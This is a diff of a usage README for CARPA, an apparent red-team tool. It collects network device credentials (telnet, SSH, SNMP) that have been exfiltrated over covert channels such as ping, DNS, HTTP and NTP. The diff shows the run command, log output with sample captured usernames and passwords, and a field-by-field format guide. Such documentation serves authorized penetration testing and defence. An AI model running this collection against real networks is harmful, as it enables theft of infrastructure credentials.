@@ -1,37 +1,86 @@
 # CARPA Usage
 ***
-## Running
-
+## Help
 ```
-pi@carpa:/home/pi/circo/carpa$ sudo ./carpa.py -v -i eth0 -f Credentials.txt
+pi@carpa:/home/pi/circo/carpa$ sudo ./carpa.py
+  ____    _    ____  ____   _
+ / ___|  / \  |  _ \|  _ \ / \
+| |     / _ \ | |_) | |_) / _ \
+| |___ / ___ \|  _ <|  __/ ___ \
+ \____/_/   \_\_| \_\_| /_/   \_\
+
+
+Author: Emilio / @ekio_jp
+Version: 1.5
+
+usage: carpa.py [-h] [-v] [-p <plugin.ini>] -i <eth0> -f <file>
+
+optional arguments:
+  -h, --help       show this help message and exit
+  -v, --verbose    Enable Debugging
+  -p <plugin.ini>  Plugin File (faraday.ini)
+  -i <eth0>        Sniff Interface
+  -f <file>        Output File
+pi@carpa:/home/pi/circo/carpa$
+```
+## Running with [Faraday](https://github.com/infobyte/faraday) Integration
+```
+pi@carpa:/home/pi/circo/carpa$ sudo ./carpa.py -v -p plugin.ini -i eth0 -f credentials.txt
+  ____    _    ____  ____   _
+ / ___|  / \  |  _ \|  _ \ / \
+| |     / _ \ | |_) | |_) / _ \
+| |___ / ___ \|  _ <|  __/ ___ \
+ \____/_/   \_\_| \_\_| /_/   \_\
+
+
+Author: Emilio / @ekio_jp
+Version: 1.5
+
 Listening.....
-2019-03-26 10:51:53 PING:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:52:03 DNS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:52:05 TRACE:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:52:16 HTTP:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:52:30 PDNS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:52:32 HTTPS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:52:35 PDNS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:52:39 PDNS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:52:45 PDNS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:53:20 PING:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:53:31 TRACE:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:53:34 DNS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:53:43 HTTP:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:53:58 HTTPS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:53:59 PDNS:200.200.200.200:t,hola,como,10.10.10.88
-2019-03-26 10:54:02 PDNS:200.200.200.200:t,hola,como,10.10.10.88
+INFO: Login to Faraday OK
+2019-10-28 15:05:15 PING:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:05:32 TRACE:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:05:35 DNS:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:05:50 HTTP:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:06:09 PDNS:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:06:10 HTTPS:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:06:13 PDNS:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:06:19 PDNS:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:06:24 PDNS:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:06:24 NTP:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
+2019-10-28 15:06:37 PING:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:06:53 DNS:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:06:54 TRACE:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:07:04 HTTP:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:07:18 PDNS:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:07:19 HTTPS:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:07:22 PDNS:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:07:27 PDNS:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:07:32 NTP:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:07:33 PDNS:200.200.200.200:t,e,s3cr3t,10.10.10.99
+2019-10-28 15:07:45 PING:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:00 DNS:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:00 TRACE:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:13 HTTP:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:24 HTTPS:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:27 PDNS:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:33 PDNS:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:36 NTP:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:39 PDNS:200.200.200.200:p,C0muun1tY,10.10.10.99
+2019-10-28 15:08:45 PDNS:200.200.200.200:p,C0muun1tY,10.10.10.99
+^C
+root@carpa:/home/pi/circo/carpa$
 ```
 
 ## Format
 ```
-2019-03-26 10:51:53 PING:200.200.200.200:t,hola,como,10.10.10.88
+2019-10-28 15:05:15 PING:200.200.200.200:t,netadm,p@ssw0rd!,10.10.10.99
 ```
 ### Timestamp we receive the credential
 ```
-2019-03-26 10:51:53
+2019-10-28 15:05:15
 ```
-### Exfiltration Technique Used (PING, DNS, TRACE, HTTP, HTTPS, PDNS)
+### Exfiltration Technique Used (PING, DNS, TRACE, HTTP, HTTPS, PDNS, NTP)
 ```
 PING
 ```
@@ -39,19 +88,19 @@ PING
 ```
 200.200.200.200
 ```
-### Protocol Used: telnet (t), ssh (s) or snmp (p)
+### Protocol Used: telnet (t), ssh (s), snmp (p) or (n) net-creds
 ```
 t
 ```
 ### Username
 ```
-hola
+netadm
 ```
 ### Password
 ```
-como
+p@ssw0rd!
 ```
 ### Internal Automation IP address
 ```
-10.10.10.88
+10.10.10.99
 ```
